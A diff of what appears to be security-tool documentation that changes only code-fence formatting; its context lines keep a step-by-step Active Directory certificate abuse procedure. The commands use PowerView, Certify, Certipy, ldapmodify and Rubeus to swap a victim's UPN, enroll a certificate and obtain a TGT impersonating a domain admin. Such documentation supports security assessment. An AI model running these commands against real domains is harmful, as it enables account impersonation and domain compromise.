@@ -19,7 +19,7 @@ The victim also has enrollment permission for an enterprise CA with the necessar
 
 Step 1: Set UPN of victim to targeted principal's `sAMAccountName`. Set the UPN of the victim principal using PowerView:
 
-```PowerShell
+```PowerShell inline
 Set-DomainObject -Identity VICTIM -Set @{'userprincipalname'='Target'}
 ```
 Step 2: Check if the `mail` attribute of victim must be set and set it if required.
@@ -28,14 +28,14 @@ Step 2: Check if the `mail` attribute of victim must be set and set it if requir
 
 Check if the victim has the `mail` attribute set using PowerView:
 
-```PowerShell
+```PowerShell inline
 Get-DomainObject -Identity VICTIM -Properties mail
 ```
 If the victim has the `mail` attribute set, continue to Step 3.
 
 If the victim does not has the `mail` attribute set, set it to a dummy mail using PowerView:
 
-```PowerShell
+```PowerShell inline
 Set-DomainObject -Identity VICTIM -Set @{'mail'='dummy@mail.com'}
 ```
 Step 3: Obtain a session as victim. There are several options for this step.
@@ -46,7 +46,7 @@ Step 4: Enroll certificate as victim.
 
 Use Certify (2.0) as the victim principal to request enrollment in the affected template, specifying the affected [EnterpriseCA](/resources/nodes/enterprise-ca):
 
-```cmd
+```cmd inline
 Certify.exe request --ca SERVER\CA-NAME --template TEMPLATE
 ```
 The certificate PFX is printed to the console in a base64-encoded format.
@@ -55,7 +55,7 @@ Step 5: Set UPN of victim to arbitrary value.
 
 Set the UPN of the victim principal using PowerView:
 
-```PowerShell
+```PowerShell inline
 Set-DomainObject -Identity VICTIM -Set @{'userprincipalname'='victim@corp.local'}
 ```
 
@@ -63,7 +63,7 @@ Step 6: Perform Kerberos authentication as targeted principal against affected D
 
 Use Rubeus to request a ticket granting ticket (TGT) from the domain, specifying the target identity to impersonate and the base64-encoded PFX obtained in Step 4:
 
-```cmd
+```cmd inline
 Rubeus.exe asktgt /certificate:<cert base64> /user:forestrootda /domain:forestroot.com /ptt
 ```
 
@@ -71,7 +71,7 @@ Rubeus.exe asktgt /certificate:<cert base64> /user:forestrootda /domain:forestro
 
 Step 1: Set UPN of victim to targeted principal's `sAMAccountName`. Set the UPN of the victim principal using Certipy:
 
-```bash
+```bash inline
 certipy account update -username ATTACKER@CORP.LOCAL -password PWD -user VICTIM -upn Target
 ```
 Step 2: Check if the `mail` attribute of victim must be set and set it if required.
@@ -80,7 +80,7 @@ Step 2: Check if the `mail` attribute of victim must be set and set it if requir
 
 Check if the victim has the `mail` attribute set using ldapsearch:
 
-```bash
+```bash inline
 ldapsearch -x -D "ATTACKER-DN" -w 'PWD' -h DOMAIN-DNS-NAME -b "VICTIM-DN" mail
 ```
 
@@ -88,7 +88,7 @@ If the victim has the `mail` attribute set, continue to Step 3.
 
 If the victim does not has the `mail` attribute set, set it to a dummy mail using ldapmodify:
 
-```bash
+```bash inline
 echo -e "dn: VICTIM-DN\nchangetype: modify\nreplace: mail\nmail: test@mail.com" | ldapmodify -x -D "ATTACKER-DN" -w 'PWD' -h DOMAIN-DNS-NAME
 ```
 Step 3: Obtain a session as victim. There are several options for this step.
@@ -99,7 +99,7 @@ Step 4: Enroll certificate as victim.
 
 Use Certipy as the victim principal to request enrollment in the affected template, specifying the affected [EnterpriseCA](/resources/nodes/enterprise-ca):
 
-```bash
+```bash inline
 certipy req -u VICTIM@CORP.LOCAL -p PWD -ca CA-NAME -target SERVER -template TEMPLATE
 ```
 
@@ -107,13 +107,13 @@ Step 5: Set UPN of victim to arbitrary value.
 
 Set the UPN of the victim principal using Certipy:
 
-```bash
+```bash inline
 certipy account update -username ATTACKER@CORP.LOCAL -password PWD -user VICTIM -upn victim@corp.local
 ```
 Step 6: Perform Kerberos authentication as targeted principal against affected DC using certificate.
 
 Request a ticket granting ticket (TGT) from the domain, specifying the certificate created in Step 4 and the IP of an affected DC:
-```bash
+```bash inline
  certipy auth -pfx TARGET.pfx -dc-ip IP
 ```
 
